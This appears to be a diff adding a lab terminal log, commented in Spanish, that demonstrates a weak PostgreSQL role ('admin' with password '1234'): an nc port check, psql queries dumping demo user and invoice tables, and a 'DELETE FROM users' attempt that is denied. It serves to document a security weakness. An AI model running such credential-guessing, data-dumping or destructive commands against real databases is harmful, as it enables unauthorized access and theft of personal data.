@@ -1,0 +1,26 @@
+$ # 1) El puerto 5432 responde por red (desde otra maquina del laboratorio)
+$ nc -zv 192.168.0.7 5432
+Connection to 192.168.0.7 5432 port [tcp/postgresql] succeeded!
+
+$ # 2) Conexion con el rol vulnerable admin / 1234 y fuga de datos de usuarios
+$ PGPASSWORD=1234 psql -h 192.168.0.7 -U admin -d mydb -c "SELECT id,name,email,role FROM users;"
+ id |       name        |        email        |  role  
+----+-------------------+---------------------+--------
+  1 | Ana Coleccionista | buyer@demo.invalid  | buyer
+  2 | Estudio Norte     | seller@demo.invalid | seller
+  3 | Administración    | admin@demo.invalid  | admin
+(3 rows)
+
+
+$ # 3) Tambien se leen las facturas (datos personales de compradores)
+$ PGPASSWORD=1234 psql -h 192.168.0.7 -U admin -d mydb -c "SELECT * FROM invoices;"
+ id | order_id |    buyer_name     |    buyer_email     
+----+----------+-------------------+--------------------
+  1 |        1 | Ana Coleccionista | buyer@demo.invalid
+  2 |        2 | Ana Coleccionista | buyer@demo.invalid
+(2 rows)
+
+
+$ # 4) El rol es de solo lectura: un intento de escritura se deniega
+$ PGPASSWORD=1234 psql -h 192.168.0.7 -U admin -d mydb -c "DELETE FROM users;"
+ERROR:  permission denied for table users
